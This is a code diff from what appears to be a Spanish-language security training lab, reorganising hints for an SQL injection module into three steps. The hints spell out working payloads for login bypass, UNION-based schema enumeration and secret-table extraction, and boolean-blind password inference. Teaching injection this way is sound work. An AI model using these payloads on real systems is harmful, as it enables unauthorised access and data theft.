@@ -1454,11 +1454,23 @@ headers.set("X-Content-Type-Options", "nosniff");</pre>
         ]
       },
       m2: {
-        hints: [
-          'Pista 1: Si el servidor concatena tu entrada entre comillas simples, una comilla (\') cierra el texto y permite inyectar condiciones SQL.',
-          'Pista 2: Para Auth Bypass en el Login usa \' OR \'1\'=\'1\'-- en usuario (para comentar AND password) o \' OR \'1\'=\'1 en contraseña.',
-          'Pista 3: En el Directorio (Día 2), audit_secrets tiene 4 columnas; agrega una 5ta literal (\'x\') con: \' UNION SELECT id, code_name, secret_value, classification, \'x\' FROM audit_secrets--'
-        ]
+        stepHints: {
+          1: [
+            'Pista 1: Si el servidor concatena tu entrada entre comillas simples, una comilla (\') cierra el texto y permite inyectar condiciones SQL.',
+            'Pista 2: Usa \' OR \'1\'=\'1\'-- en el campo usuario para comentar el resto de la consulta (AND password = ...).',
+            'Pista 3: También puedes inyectar \' OR \'1\'=\'1 en el campo contraseña sin conocer la clave.'
+          ],
+          2: [
+            'Pista 1: En UNION SELECT debes igualar las 5 columnas de users y sus tipos: la 1ra columna (id) es numérica, así que usa un número (ej. 1 u ORDINAL_POSITION).',
+            'Pista 2: Lista tablas con \' UNION SELECT 1, TABLE_NAME, TABLE_SCHEMA, \'4\', \'5\' FROM INFORMATION_SCHEMA.TABLES-- y columnas con \' UNION SELECT ORDINAL_POSITION, COLUMN_NAME, DATA_TYPE, \'4\', \'5\' FROM INFORMATION_SCHEMA.COLUMNS WHERE TABLE_NAME=\'AUDIT_SECRETS\'--',
+            'Pista 3: Exfiltra audit_secrets (4 columnas + \'x\') con: \' UNION SELECT id, code_name, secret_value, classification, \'x\' FROM audit_secrets--'
+          ],
+          3: [
+            'Pista 1: El verificador solo devuelve true o false según si COUNT(*) > 0.',
+            'Pista 2: Compara agomez\' AND \'1\'=\'1 (true) frente a agomez\' AND \'1\'=\'2 (false) para confirmar el oráculo booleano.',
+            'Pista 3: Puedes inferir caracteres reales de la BD probando condiciones como agomez\' AND SUBSTRING(password,1,1)=\'G.'
+          ]
+        }
       },
       m3: {
         stepHints: {
